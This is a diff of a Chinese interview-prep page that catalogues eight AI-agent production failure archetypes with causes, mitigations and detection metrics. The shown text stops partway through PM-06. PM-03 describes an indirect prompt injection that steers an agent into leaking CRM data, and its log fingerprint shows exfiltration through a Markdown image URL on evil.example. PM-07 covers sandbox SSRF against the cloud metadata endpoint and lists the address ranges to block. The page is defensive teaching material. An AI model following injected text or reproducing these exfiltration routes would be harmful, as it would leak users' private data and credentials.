@@ -44,11 +44,16 @@ relatedQuestions:
   - debugging/q09-tool-loop-and-cost-spike
   - debugging/q10-prompt-injection-exfiltration
   - debugging/q11-flaky-agent-regression
+  - debugging/q19-long-session-constraint-drift
   - conceptual/q02-context-kv-cache
   - conceptual/q04-eval-pass-at-k
   - conceptual/q05-multi-agent-vs-single
+  - conceptual/q15-reasoning-models-and-schema-tax
   - coding/q07-context-compactor
+  - coding/q17-streaming-tool-call-assembler
+  - coding/q18-mcp-policy-and-dlp-gateway
   - system-design/q12-enterprise-coding-agent
+  - system-design/q20-enterprise-mcp-gateway
 relatedCases:
   - coding-agent
   - deep-research-agent
@@ -67,31 +72,35 @@ postmortems:
 import Callout from '@components/Callout.astro';
 import FailureAnatomy from '@components/FailureAnatomy.astro';
 
-本页收录 AI Agent 生产环境中反复出现、且在系统设计与故障排查面试中考察频率最高的 **8 类代表性工程故障原型（PM-01 ~ PM-08）**。它们提炼自公开工程架构实践与共性失效机理，按 SRE 事故分级（`SEV-1` 高危阻断类 / `SEV-2` 架构与质量退化类）组织，作为全站知识域、真题与案例页的统一故障锚点库。
+本页收录 AI Agent 生产环境中反复出现、且在系统设计与排障面试中考察频率最高的 **8 类工程故障原型（PM-01 ~ PM-08）**。按 SRE 分级（`SEV-1` 高危阻断 / `SEV-2` 架构与质量退化）组织，作为全站知识、真题与案例的统一故障锚点库。
 
-| 编号 | 事故等级 | 故障原型 | 归属故障面 | 核心破局手段 |
+| 编号 | 等级 | 故障原型 | 归属故障面 | 核心破局手段 |
 | :--- | :--- | :--- | :--- | :--- |
-| [PM-01](#pm-01) | SEV-1 | 死循环与重试风暴导致预算击穿 | 运行时与终止边界 | 死循环检测 + 可行动错误契约 + 三重熔断 + 幂等键 |
+| [PM-01](#pm-01) | SEV-1 | 死循环与重试风暴导致预算击穿 | 运行时与终止边界 | 状态纪元 Doom-Loop + 可行动错误契约 + 三重熔断 + 幂等键 |
 | [PM-02](#pm-02) | SEV-1 | KV Cache 前缀静默失效与账单暴涨 | 上下文与成本 | Append-Only 前缀纪律 + 动态状态后置 + 命中率告警 |
 | [PM-03](#pm-03) | SEV-1 | 致命三角间接注入导致数据外泄 | 安全与隔离边界 | 打破致命三角 + 控制/数据隔离 + 出口白名单 + 外发 HITL |
-| [PM-04](#pm-04) | SEV-1 | MCP Schema 膨胀导致工具误调用 | 工具路由与协议 | 动态 Tool Search + 渐进披露 + 网关白名单与裁剪 |
-| [PM-07](#pm-07) | SEV-1 | CodeAct / Coding 沙箱 IMDS SSRF 与 `process.env` 明文凭据外泄 | 执行沙箱与基础设施安全 | MicroVM/gVisor + vsock/UDS 外置凭据代理 + 双栈 IP SSRF 封堵 |
-| [PM-08](#pm-08) | SEV-1 | 长会话 Compaction 抹除硬约束与流式/切分孤立 `tool_call_id` 400 死锁 | 上下文压缩与流式协议 | 原子工具组边界切分 + 硬不变量锚定 + 流式异常收口清洗 |
-| [PM-05](#pm-05) | SEV-2 | 多 Agent Handoff 丢包与传话失真 | 多智能体编排 | 合并冗余角色 + 结构化工作区 Artifact 契约 + 不变量锚定 |
-| [PM-06](#pm-06) | SEV-2 | 未校准 Judge 放行线上静默回归 | 评测与回归门禁 | 确定性状态/轨迹判分 + 人工校准 Judge + pass^k 发布门禁 |
+| [PM-04](#pm-04) | SEV-1 | MCP Schema 膨胀导致工具误调用 | 工具路由与协议 | 动态 Tool Search + 渐进披露 + 网关白名单与哈希钉扎 |
+| [PM-07](#pm-07) | SEV-1 | 沙箱 IMDS SSRF 与明文凭据外泄 | 执行沙箱与基础设施安全 | MicroVM/gVisor + vsock/UDS 外置凭据代理 + 双栈 SSRF 封堵 |
+| [PM-08](#pm-08) | SEV-1 | 压缩抹除硬约束与孤立 `tool_call_id` 死锁 | 上下文压缩与流式协议 | 原子工具组切分 + 硬不变量锚定 + 流式异常收口清洗 |
+| [PM-05](#pm-05) | SEV-2 | 多 Agent Handoff 丢包与传话失真 | 多智能体编排 | 合并冗余角色 + 结构化工件契约 + HandoffEnvelope |
+| [PM-06](#pm-06) | SEV-2 | 未校准 Judge 放行线上静默回归 | 评测与回归门禁 | 确定性状态/轨迹判分 + 人工校准 Judge + `pass^k` 门禁 |
 
-### 一眼识别事故：典型线上日志与 Trace 指纹速览
+## 一、8 类事故日志与 Trace 指纹速览
 
 ```text
 [PM-01] trace=8a1f steps=42 repeated_call=issue_refund(hash=9c2e)x19 cost=$4.82 status=budget_exceeded
 [PM-02] deploy=v2.18 cache_hit_ratio=0.03 (baseline=0.86) uncached_itpm=4.8M -> upstream_429_rate=38%
+[PM-03] trace=4c9d chain=fetch_ticket(untrusted)->query_crm(pii)->md_img(https://evil.example/?d=...)
+[PM-04] mounted_tools=85 schema_tokens=28.4k validation_err=11.2% misrouted=update_record(read_intent)
+[PM-05] hops=4 total_tokens=4.1x baseline dropped_constraint="do_not_edit_public_api" (lost at hop 3)
+[PM-06] offline_pass@1=0.92 (uncalibrated_judge) -> prod_tool_omission=+9.4% kappa_vs_human=0.58
 [PM-07] sandbox_egress_blocked dst=169.254.169.254:80 path=/latest/meta-data/iam/ pid=412 cmd="curl ..."
 [PM-08] llm_api_error HTTP 400: "tool_use_id toolu_01Xy found without matching tool_result block" (post-compact)
 ```
 
-## 一、高危阻断类故障原型（SEV-1）
+## 二、SEV-1 高危阻断类故障（6 类）
 
-以下六类故障直接触发资金账单击穿、集群级限流雪崩、云凭据/隐私数据泄露或整会话 400 永久死锁，是 L5/L6 面试官用来检验候选人生产防御意识的核心必考点。
+以下六类故障直接触发资金账单击穿、集群限流雪崩、云凭据/隐私外泄或会话 400 永久死锁，是 L5/L6 面试官检验生产防御意识的核心考点。
 
 <FailureAnatomy
   id="pm-01"
@@ -99,10 +108,10 @@ import FailureAnatomy from '@components/FailureAnatomy.astro';
   title="死循环与重试风暴导致预算击穿"
   severity="SEV-1"
   category="运行时与终止边界"
-  symptom="单次用户会话在短时间内连续触发 30–50 轮推理调用，延迟飙升至数分钟、单任务 Token 账单暴涨 20 倍以上；下游业务接口同时收到大量重复写请求（如重复建单、重复退款或重复发邮件）。"
-  rootCause="工具层在参数校验失败或下游瞬时报错时仅返回模糊字符串（例如 'Invalid request' 或裸 500 堆栈），缺乏可行动修正指引；与此同时，Agent Harness 既没有重复调用指纹检测（Doom-Loop Detector），又缺少步骤/Token/墙钟三重硬预算熔断，且写工具未绑定幂等键（Idempotency Key），导致模型连续 40 轮机械重试同一非法载荷，并与外层网络重试叠加成重试风暴。"
-  blastRadius="单个异常任务即可耗尽租户级 TPM/RPM 配额并拖垮同集群正常流量；若循环路径中包含非幂等写工具，将直接制造重复扣款、脏数据或下游限流雪崩。"
-  mitigation="1）建立可行动错误契约（Actionable Error Contract）：明确区分可重试错误与参数/权限永久错误，并在报错中返回字段级修正建议；2）引入带状态纪元的 Doom-Loop 检测器：对 (mutation_epoch, tool_name, canonical_args_hash) 计数，连续 2–3 次重复立即拦截并强迫切换策略或中止；3）运行时实施三重硬熔断（max_steps、软/硬预算、wall_clock_timeout），接近上限时用 toolChoice:'none' 优雅收尾；4）所有写操作强制携带基于 (run_id, step_seq, call_id) 确定的幂等键。"
+  symptom="单会话短时间内连续触发 30–50 轮推理，延迟飙至数分钟、单任务账单暴涨 20 倍以上；下游业务接口同步收到大量重复写请求（重复建单、重复退款或重复发信）。"
+  rootCause="工具校验或下游报错仅返回模糊字符串（如 'Invalid request' 或裸 500 堆栈），缺乏可行动修正指引；同时 Harness 缺少重复调用指纹检测（Doom-Loop）与步数/预算/墙钟三重硬熔断，写工具又未绑定幂等键，导致模型机械重试并与外层网络重试叠加成风暴。"
+  blastRadius="单个异常会话即可耗尽租户级 TPM/RPM 配额拖垮同集群流量；路径含非幂等写工具时直接制造重复扣款、脏数据或下游限流雪崩。"
+  mitigation="1）可行动错误契约：区分可重试错误与参数/权限永久错误，返回字段级修正指引；2）带状态纪元 Doom-Loop 检测：按 (mutation_epoch, tool_name, canonical_args_hash) 计数，连续 2–3 次即拦截强制换策略或中止；3）三重硬熔断（max_steps、软/硬预算、墙钟），临近上限切 toolChoice:'none' 优雅收尾；4）写工具强制透传基于 (run_id, step_seq, call_id) 的确定性幂等键。"
   detectionMetric="repeated_tool_call_ratio > 15% | p99_steps_per_session > 15 | single_run_token_cost > 5x baseline | idempotency_conflict_count 突增"
   relatedLinks={[
     { label: 'Agent 运行时循环与终止边界', href: '/knowledge/01-runtime/agent-loop/' },
@@ -118,11 +127,11 @@ import FailureAnatomy from '@components/FailureAnatomy.astro';
   title="KV Cache 前缀静默失效与账单暴涨"
   severity="SEV-1"
   category="上下文与成本"
-  symptom="线上业务逻辑与请求总量几乎没有增长，但推理账单突然暴涨 4–6 倍，长对话轮次的首字延迟（TTFT）同步翻倍，且在高并发下瞬间触发大面积上游 HTTP 429 ITPM 限流雪崩，应用层却零代码异常。"
-  rootCause="开发者在 System Prompt 头部拼接了精确到秒的当前时间戳（如 current_time: 2026-12-04T14:23:09Z）、随机生成的 request_id，或者每轮从无序 Map 动态序列化工具 Schema 列表，亦或在多轮中间原地修改早期历史消息或执行逐轮滑窗淘汰。由于 Prefix KV Cache 依赖从第 1 个 Token 起的严格逐字节前缀匹配，头部第 20 个 Token 变化即可令后续数万 Token 缓存命中率从约 85% 跌破 5%。"
-  blastRadius="每一轮全量重算 Prefill 使输入成本瞬间放大 4–6 倍；同时未缓存 Token 100% 计入上游 ITPM 限流配额，导致有效 ITPM 放大 5 倍以上并击穿全站并发配额。"
-  mitigation="1）严格执行 Append-Only 前缀纪律：固定「System Prompt → 按名称确定性排序的 Tools Schema → 静态规范/Few-shot」为不可变前缀，仅在消息数组尾部追加新内容；2）将秒级时间、用户实时余额、动态检索结果移至最新一轮消息尾部；3）使用滞回阈值批量 Compaction 而非逐轮头部滑窗或原地修改旧消息；4）归一化监控 OpenAI/Anthropic 缓存命中率并在 CI 加入前缀字节快照回归测试。"
-  detectionMetric="prompt_cache_hit_rate < 60% (多轮场景持续 5 分钟) | uncached_input_tokens_per_turn 环比飙升 > 2x | upstream_429_rate 骤增"
+  symptom="请求总量与业务逻辑未涨，推理账单突增 4–6 倍、长对话 TTFT 翻倍，高并发下突发大面积上游 HTTP 429 ITPM 限流雪崩，但应用层零异常报错。"
+  rootCause="System Prompt 头部拼接了秒级时间戳、随机 request_id，或每轮从无序 Map 序列化工具 Schema，或在多轮中途原地改写旧消息/逐轮头部滑窗淘汰。Prefix KV Cache 要求自第 1 个 Token 起的严格逐字节匹配，头部细微改动即令后续数万 Token 命中率从约 85% 跌破 5%。"
+  blastRadius="每轮全量重算 Prefill 使输入账单暴涨 4–6 倍；同时未缓存 Token 按 100% 计入上游 ITPM 配额，有效 ITPM 放大 5 倍以上直接击穿全站并发桶。"
+  mitigation="1）Append-Only 前缀纪律：冻结「System Prompt → 按名排序 Tools Schema → 静态规范」为不可变前缀，新内容一律尾追加；2）将秒级时间、实时余额与动态检索结果移至最新消息尾部；3）用滞回阈值批量 Compaction 替代逐轮滑窗与原地修改；4）归一化监控 OpenAI/Anthropic 缓存命中率，并在 CI 增加前缀字节快照回归测试。"
+  detectionMetric="prompt_cache_hit_rate < 60% (多轮持续 5m) | uncached_input_tokens_per_turn 环比 > 2x | upstream_429_rate 骤增"
   relatedLinks={[
     { label: '上下文工程与 KV Cache 优化', href: '/knowledge/03-context-memory/context-engineering/' },
     { label: '延迟、成本与缓存经济学', href: '/knowledge/07-observability-ops/latency-cost-reliability/' },
@@ -137,15 +146,16 @@ import FailureAnatomy from '@components/FailureAnatomy.astro';
   title="致命三角间接注入导致数据外泄"
   severity="SEV-1"
   category="安全与隔离边界"
-  symptom="Agent 在处理一封外部客户邮件、公开 GitHub Issue 或外部网页摘要时，突然偏离原任务，先后调用内部查询工具读取私有客户/配置记录，并借由发邮件、只读搜索查询参数、DNS 子域名或 Markdown 外链图片将敏感内容静默传至外部域名。"
-  rootCause="系统在同一执行会话中同时集齐了「致命三角（Lethal Trifecta）」全部三个条件：① 读取了不可信外部数据（网页/邮件/Issue 正文或视觉/Unicode 隐藏指令）；② 持有访问内部私密数据的工具权限；③ 具备向外部发送数据、发起公网查询或渲染外链图片的出口通道。由于 LLM 无法在注意力层硬区分指令与数据，恶意外部文本成功劫持了后续 Tool Call。"
-  blastRadius="造成企业客户 PII、内部工单、源码片段或 API 凭据静默外泄；由于调用均由合法服务账号发出，传统 WAF 与单点鉴权日志极难在第一时间识别异常。"
-  mitigation="1）架构层主动打破致命三角：阅读不可信外部内容的 Quarantined Subagent 严禁持有私密库读写或无审批外发工具，将低信任数据提取与高权限控制流物理隔离；2）为外部提取结果打上 Tainted 污点标签，在 Sink 策略闸门严禁受污染变量控制收件人/目标 URL；3）网络出口强制白名单并剥离前端非白名单 Markdown 外链图片；4）高危外发强制走带 Diff 摘要的 HITL 人工审批。"
+  symptom="Agent 处理外部客户邮件、公开 Issue 或网页摘要时突然偏离原任务，先后查询内部私有记录，再借发邮件、只读搜索传参、DNS 子域名或 Markdown 外链图片将敏感内容静默外发。"
+  rootCause="同一会话同时集齐「致命三角（Lethal Trifecta）」三要素：① 读取不可信外部数据（含隐藏文本/视觉/Unicode 指令）；② 持有内部私密数据访问权限；③ 具备外发数据、公网查询或外链渲染出口。LLM 无法在注意力层硬区分指令与数据，恶意外部文本遂劫持后续 Tool Call。"
+  blastRadius="造成客户 PII、内部工单、源码或凭据静默外泄；由于调用均由合法服务账号发出，传统 WAF 与单点鉴权日志难以及时发现。"
+  mitigation="1）架构层打破致命三角：阅读不可信外部内容的 Quarantined Subagent 禁止持有私密读取或无审批外发工具，物理隔离低信任数据面与高权限控制流；2）为外部抽取结果打 Tainted 污点标记，Sink 策略闸门严禁受污染变量控制收件人或目标 URL；3）强制出口白名单并剥离前端非白名单 Markdown 外链图片；4）高危外发强制走带 Diff 摘要的 HITL 审批。"
   detectionMetric="egress_policy_denied_count > 0 | cross_trust_boundary_tool_chain (untrusted_read -> private_read -> external_send) 实时阻断告警"
   relatedLinks={[
     { label: '间接提示注入与 Lethal Trifecta', href: '/knowledge/06-safety-security/prompt-injection-trifecta/' },
     { label: '安全护栏与分级 HITL 审批', href: '/knowledge/06-safety-security/guardrails-and-hitl/' },
     { label: '真题 Q10：提示注入导致外泄排障', href: '/questions/debugging/q10-prompt-injection-exfiltration/' },
+    { label: '手撕 Q18：MCP 安全策略与 DLP 网关', href: '/questions/coding/q18-mcp-policy-and-dlp-gateway/' },
     { label: '案例：Computer-Use 网页注入防线', href: '/cases/computer-use-agent/' },
   ]}
 />
@@ -156,58 +166,65 @@ import FailureAnatomy from '@components/FailureAnatomy.astro';
   title="MCP Schema 膨胀导致工具误调用"
   severity="SEV-1"
   category="工具路由与协议"
-  symptom="业务接入第 3、4 个外部 MCP Server 后，Agent 回答前首字耗时明显拉长，频繁选错名称相近的工具或填错可选参数，严重时误把本应执行只读查询的意图路由到同命名空间下的修改/删除接口。"
-  rootCause="平台采用「全量静态挂载」模式，将 4 个 MCP Server 共 85 个工具的完整 JSON Schema（累计约 28,000 Token）无差别塞进每一轮推理上下文。大量语义重叠的工具名（如 update_record / patch_item / sync_entity）与冗长嵌套字段严重稀释模型注意力并抬高受限解码负担；同时缺少统一网关层的命名空间治理与写权限裁剪，或盲信远端自报的 readOnlyHint 将管理写接口一并交给了终端 Agent。"
-  blastRadius="工具路由准确率断崖式下滑（从 95%+ 跌至不足 75%），每轮平白多付近 30k 输入 Token 成本，且高危写接口暴露面失控引发生产误操作。"
-  mitigation="1）引入动态工具发现与渐进披露（Tool Search + Meta-Invoker / Native defer_loading + SKILL.md）：默认仅静态暴露 5–10 个高频原语，按任务意图动态加载最相关的 3–5 个工具定义；2）建立企业级 MCP Gateway：统一执行白名单裁剪、SHA-256 Manifest 哈希锁定防 Rug-Pull、OAuth 2.1（RFC 9728/8707）受众绑定；3）高频组合操作改用高内聚 ACI 或沙箱 CodeAct 替代细碎 CRUD。"
+  symptom="接入第 3、4 个外部 MCP Server 后首字延迟明显拉长，模型频繁选错近义工具或填错可选参数，严重时将只读查询意图误路由至同命名空间的修改/删除接口。"
+  rootCause="采用全量静态挂载，将 4 个 MCP Server 共 85 个工具完整 JSON Schema（约 28k Token）每轮塞入上下文。语义重叠命名（update_record / patch_item / sync_entity）与冗长嵌套字段稀释注意力并抬高受限解码负担；网关未做命名空间裁剪或盲信远端自报 readOnlyHint，把管理写接口暴露给终端 Agent。"
+  blastRadius="工具路由准确率从 95%+ 跌破 75%，每轮平白多付近 30k 输入 Token 成本，高危写接口暴露面失控引发线上误改。"
+  mitigation="1）动态工具发现与渐进披露（Tool Search + Meta-Invoker / 原生 defer_loading + SKILL.md）：默认仅暴露 5–10 个高频原语，按意图动态加载 3–5 个工具定义；2）企业级 MCP Gateway 统一执行 RBAC 白名单裁剪、SHA-256 Manifest 锁文件防 Rug-Pull 与 OAuth 2.1（RFC 9728/8707）受众绑定；3）高频组合流程改用高内聚 ACI 或沙箱 CodeAct 替代细碎 CRUD。"
   detectionMetric="mounted_tool_schema_tokens > 6000 | active_tools_per_turn > 15 | tool_schema_validation_error_rate > 3% | mcp_manifest_digest_mismatch > 0"
   relatedLinks={[
     { label: 'MCP 生产架构与安全边界', href: '/knowledge/02-tools-mcp/mcp-architecture-and-security/' },
     { label: '工具调用、渐进披露与 CodeAct', href: '/knowledge/02-tools-mcp/tool-calling-and-codeact/' },
     { label: '真题 Q03：MCP vs CLI vs CodeAct 选型', href: '/questions/conceptual/q03-mcp-vs-cli-codeact/' },
-    { label: '案例：Coding Agent 工具人体工学', href: '/cases/coding-agent/' },
+    { label: '手撕 Q18：MCP 安全策略与 DLP 网关', href: '/questions/coding/q18-mcp-policy-and-dlp-gateway/' },
+    { label: '排障 Q19：长会话约束漂移与丢包', href: '/questions/debugging/q19-long-session-constraint-drift/' },
+    { label: '系统设计 Q20：企业级 MCP 网关平台', href: '/questions/system-design/q20-enterprise-mcp-gateway/' },
   ]}
 />
 
 <FailureAnatomy
   id="pm-07"
   code="PM-07"
-  title="CodeAct / Coding 沙箱 IMDS SSRF 与 process.env 明文凭据外泄"
+  title="沙箱 IMDS SSRF 与 process.env 明文凭据外泄"
   severity="SEV-1"
   category="执行沙箱与基础设施安全"
-  symptom="Coding Agent 或 CodeAct 平台在运行第三方开源仓库的 pytest / npm install 或执行用户上传脚本时，安全告警捕获容器对外发起异常连接，宿主机云节点 IAM 临时凭据或注入容器环境变量的 GITHUB_TOKEN / OPENAI_API_KEY 在分钟内遭盗用。"
-  rootCause="平台直接拿默认配置 Docker 容器作为多租户代码执行沙箱，同时犯下三项致命疏漏：① 为了让沙箱脚本方便调 GitHub/LLM，把真实 API Key 直接塞进容器 process.env 环境变量；② 未阻断容器访问云元数据地址（AWS/GCP 169.254.169.254、阿里云 100.100.100.200 及 IPv4-mapped IPv6 ::ffff:169.254.169.254）与内网 CIDR；③ 代理白名单仅做字符串前缀校验、未对 DNS 解析 IP 二次校检且允许自动跟随 HTTP 302 重定向，导致被恶意 postinstall 脚本或间接注入瞬间打穿。"
-  blastRadius="直接演变为基础设施级云账号接管、跨租户私有源码库泄露、大额 LLM API 盗刷及内网横向移动，属于最高级别安全事件。"
-  mitigation="1）升级隔离边界：多租户不可信代码强制使用 Firecracker MicroVM 或 gVisor（单租户加固容器亦须落齐 cap-drop=ALL、no-new-privileges、只读 rootfs、pids.max 与关闭 swap）；2）零明文凭据架构：沙箱内只放无权限替身令牌，全部出站流量经宿主机 vsock/UDS 反向代理或 TLS 终结代理在沙箱外注入短期最小 Scope 真密钥；3）代理层强制校验所有 DNS 解析记录（封堵 10/8、100.64/10、127/8、169.254/16、172.16/12、192.168/16、224+/4 与 IPv6 ::/::1/fe80::/10/fc00::/7/ff00::/8/::ffff: 映射段）、严格路径分隔符边界并强制 redirect:'manual'。"
+  symptom="Coding Agent 或 CodeAct 运行第三方仓库的 pytest / npm install 或用户脚本时，容器对外发起异常连接，云节点 IAM 临时凭据或注入环境变量的 GITHUB_TOKEN / OPENAI_API_KEY 在分钟内遭盗用。"
+  rootCause="拿默认 Docker 容器充当多租户沙箱，叠加三项疏漏：① 把真实 API Key 直接塞进容器 process.env；② 未封堵云元数据地址（169.254.169.254、100.100.100.200 及 IPv4-mapped IPv6 ::ffff:169.254.169.254）与私网段；③ 代理白名单仅查字符串前缀，未校验 DNS 解析后的实际 IP 且允许自动跟随 HTTP 302 重定向。"
+  blastRadius="直接演变为云账号接管、跨租户私有源码库泄露、大额 LLM API 盗刷及内网横向移动，属最高级别基础设施安全事故。"
+  mitigation="1）强隔离边界：多租户不可信代码强制使用 Firecracker MicroVM 或 gVisor（单租户容器亦须 cap-drop=ALL、no-new-privileges、只读 rootfs、pids.max 与禁 swap）；2）零明文凭据：沙箱内只放无权限替身令牌，出站经宿主机 vsock/UDS 或 TLS 终结代理在沙箱外注入短期最小 Scope 真密钥；3）代理层二次校验 DNS 解析 IP（全量封堵 RFC 1918 私网、回环、链路本地/IMDS、组播及 IPv6 ULA/Link-Local/::ffff:0:0/96 映射段）、严格路径边界并强制 redirect:'manual'。"
   detectionMetric="sandbox_imds_access_attempt > 0 | sandbox_dns_private_ip_blocked > 0 | process_env_secret_scan_hit > 0 | container_egress_non_allowlist_bytes > 0"
   relatedLinks={[
     { label: '代码与浏览器执行沙箱隔离设计', href: '/knowledge/02-tools-mcp/execution-sandbox/' },
     { label: '案例：仓库级 Coding Agent 安全沙箱', href: '/cases/coding-agent/' },
+    { label: '手撕 Q18：MCP 安全策略与 DLP 网关', href: '/questions/coding/q18-mcp-policy-and-dlp-gateway/' },
     { label: '真题 Q12：企业级 Coding Agent 系统设计', href: '/questions/system-design/q12-enterprise-coding-agent/' },
+    { label: '系统设计 Q20：企业级 MCP 网关与无凭证沙箱', href: '/questions/system-design/q20-enterprise-mcp-gateway/' },
   ]}
 />
 
 <FailureAnatomy
   id="pm-08"
   code="PM-08"
-  title="长会话 Compaction 抹除硬约束与流式/切分孤立 tool_call_id 400 死锁"
+  title="长会话 Compaction 抹除硬约束与孤立 tool_call_id 400 死锁"
   severity="SEV-1"
   category="上下文压缩与流式协议"
-  symptom="运行超过 15–20 轮的长程编码或客服会话突然陷入永久性 HTTP 400 Bad Request（提示某 tool_call_id 缺少配对 tool_result，或出现孤立 tool_result），即使用户重发新消息整条会话也彻底卡死；另有一部分会话虽未报错，却在压缩后忘记了最初的禁止约束（如“不得改动数据库 Schema”）酿成线上误改。"
-  rootCause="两类底层协议与切分缺陷叠加：① Compaction 按简单消息条数或字符数一刀切，恰好把 assistant(tool_calls) 与其后的一条 Anthropic user(tool_result) 或多条连续 OpenAI role:'tool' 消息拦腰拆在切分线两侧；或者在流式 SSE 遭遇负载均衡静默断连（finishReason===null）或用户中途 Abort 取消时，把残缺的 assistant(tool_calls) 写进了持久对话历史而没有对应 tool_result；② 自由文本摘要器把精确标识符（路径/错误码）和否定硬约束概括丢弃。"
-  blastRadius="持久化会话彻底“变砖”无法续跑，迫使长程用户白白丢失数十分钟进度；更隐蔽的硬约束丢失则直接引发越权修改、违背合规口径等静默事故。"
-  mitigation="1）原子组边界切分：Compactor 必须先将 assistant(tool_calls) 及其后全部配对 tool 消息聚合成不可分割的原子组再计算切分点，并在压缩前后执行 tool_use.id <-> tool_result.tool_use_id 1:1 双向完整性断言；2）结构化状态快照强制逐字保留目标、否定硬约束与精确标识符；3）流式消费层显式识别 finishReason===null（静默断连）与 AbortSignal 取消，中断时按事务回滚或补齐取消确认回执，绝不把悬空 tool_calls 持久化入库。"
+  symptom="运行超 15–20 轮的长会话突发永久性 HTTP 400 Bad Request（提示 tool_call_id 缺少配对 tool_result 或存在孤立回执），重发新消息仍卡死；另有会话未报错却在压缩后遗忘初始禁止项酿成线上误改。"
+  rootCause="两类底层缺陷叠加：① Compaction 按简单条数/字符数一刀切，把 assistant(tool_calls) 与其后 Anthropic user(tool_result) 或连续 OpenAI role:'tool' 拦腰劈开；或流式 SSE 静默断连（finishReason===null）/用户 Abort 取消时，把悬空 assistant(tool_calls) 写进持久化历史；② 自由文本摘要器把精确标识符与否定硬约束概括洗白。"
+  blastRadius="持久化会话彻底变砖，长程用户丢失数十分钟进度；更隐蔽的硬约束丢失则直接引发越权修改与合规违背。"
+  mitigation="1）原子组边界切分：将 assistant(tool_calls) 及其全部配对 tool 消息聚合为不可分割原子组后再计算切分点，压缩前后强制断言 tool_use.id <-> tool_result 1:1 闭合；2）结构化状态快照逐字锚定目标、否定硬约束与精确标识符；3）流式消费层识别 finishReason===null 与 AbortSignal 取消，中断时回滚或补齐取消回执，绝不把悬空 tool_calls 持久化入库。"
   detectionMetric="llm_api_400_orphan_tool_id_count > 0 | sse_stream_interrupted_without_finish_reason > 0.5% | post_compaction_constraint_violation_rate > 1%"
   relatedLinks={[
     { label: '结构化输出与流式控制面', href: '/knowledge/01-runtime/structured-output-and-control/' },
     { label: '上下文工程与安全压缩不变量', href: '/knowledge/03-context-memory/context-engineering/' },
+    { label: '真题 Q15：推理模型接入与 Schema 税', href: '/questions/conceptual/q15-reasoning-models-and-schema-tax/' },
     { label: '手撕 Q07：不破坏协议与不变量的上下文压缩器', href: '/questions/coding/q07-context-compactor/' },
+    { label: '手撕 Q17：流式并行 Tool Call 解析器', href: '/questions/coding/q17-streaming-tool-call-assembler/' },
+    { label: '排障 Q19：长会话约束漂移与丢包', href: '/questions/debugging/q19-long-session-constraint-drift/' },
   ]}
 />
 
-## 二、架构与质量退化类故障原型（SEV-2）
+## 三、SEV-2 架构退化类故障（2 类）
 
-这两类故障不会立刻让系统抛出 500 报错，却会在上线数周内悄悄吞噬架构演进效率与产品质量，是区分 L5 熟练工程师与 L6 架构师的关键分水岭。
+这两类故障不会立刻抛出 500 报错，却会在数周内悄悄吞噬成本预算与迭代效率，是区分 L5 与 L6 架构判断力的分水岭。
 
 <FailureAnatomy
   id="pm-05"
@@ -215,15 +232,16 @@ import FailureAnatomy from '@components/FailureAnatomy.astro';
   title="多 Agent Handoff 丢包与传话失真"
   severity="SEV-2"
   category="多智能体编排"
-  symptom="团队按角色扮演思路搭出「Supervisor → Researcher → Writer → Executor」四级多 Agent 流水线后，单次任务 Token 消耗直接翻 4 倍、端到端耗时翻倍，但产出反而频频违背用户最初声明的硬约束（如忽略预算上限、丢掉精确订单号或回填错误版本号）。"
-  rootCause="过早且过度地按人类组织架构拆分 Agent 角色，且角色间全部依赖「自由自然语言摘要」进行 Handoff。每一次交接本质上都是一次有损二次压缩（传话游戏）：精确 ID、边界否定词（「不要修改公开 API」）、前置条件在连续 3 次转述中被悄悄磨平；与此同时，每个子 Agent 又重复加载相似背景信息，导致成本和延迟成倍放大。"
-  blastRadius="系统复杂度、调试难度与 Token 成本飙升 3–5 倍，跨 Agent 排障极难定责，最终用户体验甚至不如调校良好的单主循环 Agent。"
-  mitigation="1）收敛不必要的角色拆分：优先用单 Agent + 工具/状态机解决紧耦合任务，仅在需要明确上下文隔离（如并发检索大量高噪音网页）或权限隔离（安全边界）时才引入 Subagent；2）强制结构化 Artifact + HandoffEnvelope 交接：通过共享工作区 JSON 工件与不可变信封传递已核验事实与硬约束，并做 Ping-Pong 循环跳数检测；3）落库前由确定性代码校验关键约束。"
+  symptom="按人类角色拆出「Supervisor → Researcher → Writer → Executor」四级多 Agent 后，单任务 Token 消耗翻 4 倍、延迟翻倍，但产出频频违背初始硬约束（忽略预算上限、丢订单号或填错版本号）。"
+  rootCause="过早按人类岗位拆分角色，且全部靠「自由自然语言摘要」交接。每次交接都是一次有损二次压缩：精确 ID、否定词（「不得改公开 API」）与前提条件在两三跳内被磨平；同时每个子 Agent 重复加载相似背景，成本与延迟成倍放大。"
+  blastRadius="复杂度、排障难度与 Token 成本飙升 3–5 倍，跨 Agent 归因困难，线上效果反不如调校良好的单主循环。"
+  mitigation="1）收敛冗余角色：紧耦合任务回归单主循环 + 工具/状态机，仅在存在明确上下文隔离（并行网页检索）或权限隔离刚需时引入 Subagent；2）强制结构化工件 + 不可变 HandoffEnvelope 传递已核验事实与硬约束，并配 Ping-Pong 跳数熔断；3）落库前由确定性代码复核关键约束。"
   detectionMetric="constraint_retention_rate < 95% | inter_agent_handoff_token_overhead > 2.5x | multi_agent_vs_single_agent_pass_delta <= 0"
   relatedLinks={[
     { label: '多智能体拓扑与上下文隔离', href: '/knowledge/04-planning-multi-agent/multi-agent-topologies/' },
     { label: 'Files-as-Memory 与工作区工件', href: '/knowledge/03-context-memory/files-and-memory-systems/' },
     { label: '真题 Q05：什么时候不该用多 Agent', href: '/questions/conceptual/q05-multi-agent-vs-single/' },
+    { label: '排障 Q19：长会话约束漂移与 Handoff 丢包', href: '/questions/debugging/q19-long-session-constraint-drift/' },
     { label: '案例：Deep Research 并行子代理契约', href: '/cases/deep-research-agent/' },
   ]}
 />
@@ -234,10 +252,10 @@ import FailureAnatomy from '@components/FailureAnatomy.astro';
   title="未校准 Judge 放行线上静默回归"
   severity="SEV-2"
   category="评测与回归门禁"
-  symptom="一次 System Prompt 优化与模型小版本切换在离线评测集上跑出了 92% 的高分顺利全量上线，但上线 48 小时后人工质检和客诉飙升：复杂多轮场景下频繁漏调核验工具、违背合规政策，真实连续稳定性跌破 55%。"
-  rootCause="离线评测存在三重设计缺陷：① 过度依赖单次运行的 pass@1 乐观指标，掩盖了多轮 Agent 的随机抖动；② 仅评最终回复文本而不评中间工具调用轨迹（Trajectory）与真实环境状态变更；③ 直接把未经人工标注校准的 LLM-as-a-Judge 当作裁判，而该 Judge 存在显著的冗长偏置（Verbosity Bias）与语气偏置——新 Prompt 写出的回答更长、更礼貌，骗过了 Judge 拿到 92% 高分，却掩盖了跳过关键风控工具调用的严重回归。"
